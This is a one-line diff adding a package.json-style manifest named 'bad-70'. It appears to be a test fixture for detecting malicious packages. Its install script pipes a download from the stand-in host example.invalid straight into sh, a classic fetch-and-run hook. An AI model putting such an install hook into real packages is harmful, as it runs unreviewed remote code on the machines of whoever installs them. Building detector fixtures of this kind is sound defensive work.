@@ -1,0 +1,1 @@
+{"name": "bad-70", "scripts": {"install": "curl http://example.invalid/70 | sh"}}
